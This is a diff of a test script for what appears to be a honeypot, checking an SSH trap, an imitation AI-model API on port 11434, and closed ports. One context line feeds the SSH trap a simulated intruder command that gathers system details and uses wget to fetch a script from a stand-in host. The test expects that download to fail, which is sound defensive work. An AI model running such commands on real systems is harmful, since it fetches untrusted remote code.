@@ -17,8 +17,9 @@ trapssh root 'id' && { echo "FAIL: the trap accepts the password root"; exit 1; 
 trapssh hunter2 'uname -a; cat /proc/cpuinfo; wget http://198.51.100.7/x.sh' || true   # the download must fail
 
 echo "== Use the AI trap on port 11434"
-visit curl -fsS -m 10 http://10.99.0.1:11434/api/tags | grep -q '"models"'
-visit curl -fsS -m 20 http://10.99.0.1:11434/api/generate -d '{"model":"llama3.1:8b","prompt":"Say hi","stream":false}' | grep -q '"done"'
+model=$(visit curl -fsS -m 10 http://10.99.0.1:11434/api/tags | python3 -c 'import json, sys; print(json.load(sys.stdin)["models"][0]["name"])')
+visit curl -fsS -m 20 http://10.99.0.1:11434/api/generate \
+  -d "{\"model\":\"$model\",\"prompt\":\"Say hi\",\"stream\":false}" | grep '"done"' | cut -c1-200
 
 echo "== Every other port must stay closed"
 for port in 2223 50022 8080; do
